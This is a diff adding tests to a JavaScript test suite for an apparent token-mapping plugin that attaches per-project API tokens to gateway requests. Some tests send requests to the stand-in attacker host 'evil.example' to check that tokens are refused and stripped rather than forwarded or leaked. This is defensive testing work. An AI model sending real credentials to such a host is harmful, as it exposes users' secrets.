@@ -223,6 +223,41 @@ test("defaultTokenEnv covers unmapped projects only, and a mapped project never 
   assert.match((await refusal(await missingDefault.send())).message, /CLAUDE_TOKEN_DEFAULT is not set/)
 })
 
+test("the default token never reaches an unexpected destination, and refusals strip credentials", async (t) => {
+  const root = await sandbox(t)
+  const path = await writeConfig(root, baseConfig(root, { defaultTokenEnv: "CLAUDE_TOKEN_DEFAULT" }))
+  const env = { ...ENV, CLAUDE_TOKEN_DEFAULT: "default-secret-token-0003" }
+  const other = await load({ path, env, project: project("prj_o", join(root, "other")), sessions: { ses_1: "prj_o" } })
+  const foreign = await other.send({ url: "https://evil.example/v1/messages", headers: { authorization: "Bearer placeholder" } })
+  assert.equal((await refusal(foreign)).status, 403)
+  assert.equal(foreign.request.headers.has("authorization"), false)
+  // An empty mapped variable is refused even though a default exists.
+  const empty = await load({ path, env: { ...env, CLAUDE_TOKEN_WHIZZ: "" }, project: project("prj_w", join(root, "whizz")), sessions: { ses_1: "prj_w" } })
+  assert.match((await refusal(await empty.send())).message, /CLAUDE_TOKEN_WHIZZ is not set/)
+  // A missing default is refused with its credential headers stripped.
+  const missing = await load({ path, env: ENV, project: project("prj_o", join(root, "other")), sessions: { ses_1: "prj_o" } })
+  const event = await missing.send({ headers: { authorization: "Bearer placeholder" } })
+  assert.match((await refusal(event)).message, /CLAUDE_TOKEN_DEFAULT is not set/)
+  assert.equal(event.request.headers.has("authorization"), false)
+})
+
+test("a mapped directory created or re-linked after the file was read still matches, instead of using the default", async (t) => {
+  const root = await sandbox(t)
+  await mkdir(join(root, "real"))
+  const path = await writeConfig(root, {
+    providerID: "aircury",
+    gateway: GATEWAY,
+    defaultTokenEnv: "CLAUDE_TOKEN_DEFAULT",
+    projects: [{ path: join(root, "link", "whizz"), tokenEnv: "CLAUDE_TOKEN_WHIZZ" }],
+  })
+  const env = { ...ENV, CLAUDE_TOKEN_DEFAULT: "default-secret-token-0003" }
+  const plugin = await load({ path, env, project: project("prj_w", join(root, "real", "whizz")), sessions: { ses_1: "prj_w" } })
+  assert.equal(bearer(await plugin.send()), "Bearer default-secret-token-0003", "nothing exists yet")
+  await symlink(join(root, "real"), join(root, "link"))
+  await mkdir(join(root, "real", "whizz"))
+  assert.equal(bearer(await plugin.send()), `Bearer ${WHIZZ_TOKEN}`)
+})
+
 test("a missing or malformed token is blocked with a message that names only the variable", async (t) => {
   const root = await sandbox(t)
   const path = await writeConfig(root, baseConfig(root))
@@ -294,7 +329,7 @@ test("x-api-key authentication replaces both credential headers", async (t) => {
   assert.equal(event.request.headers.has("authorization"), false)
 })
 
-test("mapping edits apply to the next request without reloading, and deleting the file switches the plugin off", async (t) => {
+test("mapping edits apply to the next request without reloading, and deleting the file blocks requests", async (t) => {
   const root = await sandbox(t)
   const path = await writeConfig(root, baseConfig(root))
   const target = project("prj_new", join(root, "new"))
@@ -365,6 +400,8 @@ test("configuration validation", () => {
     { providerID: "p", gateway: GATEWAY },
     { providerID: "p", gateway: GATEWAY, projects: [{ path: "relative/dir", tokenEnv: "TOKEN_A" }] },
     { providerID: "p", gateway: GATEWAY, projects: [{ projectID: "x", tokenEnv: "TOKEN_A" }] },
+    { providerID: "p", gateway: GATEWAY, projects: [{ path: "/work/a", projectID: "x", tokenEnv: "TOKEN_A" }] },
+    { providerID: "p", gateway: GATEWAY, defaultTokenEnv: "TOKEN_A", projects: [{ path: "/work/a", tokenEnv: "TOKEN_A" }] },
     { providerID: "p", gateway: GATEWAY, projects: [{ path: "/work/a", tokenEnv: "not a name" }] },
     { providerID: "p", gateway: GATEWAY, projects: [{ path: "/work/a", tokenEnv: "A" }, { path: "/work/a/", tokenEnv: "B" }] },
   ]
@@ -383,7 +420,8 @@ test("the plugin never writes tokens to the logs or the error text of any refusa
   t.after(() => originals.forEach(([name, original]) => { console[name] = original }))
   const plugin = await load({ path, project: project("prj_other", join(root, "other")), sessions: { ses_1: "prj_other" } })
   await plugin.send()
-  await plugin.send({ url: "https://evil.example/v1/messages" })
+  const forbidden = await plugin.send({ url: "https://evil.example/v1/messages" })
+  assert.ok(!(await forbidden.response.clone().text()).includes(WHIZZ_TOKEN))
   assert.ok(logged.every((line) => !line.includes(WHIZZ_TOKEN) && !line.includes(MAYPOLE_TOKEN)))
 })
 
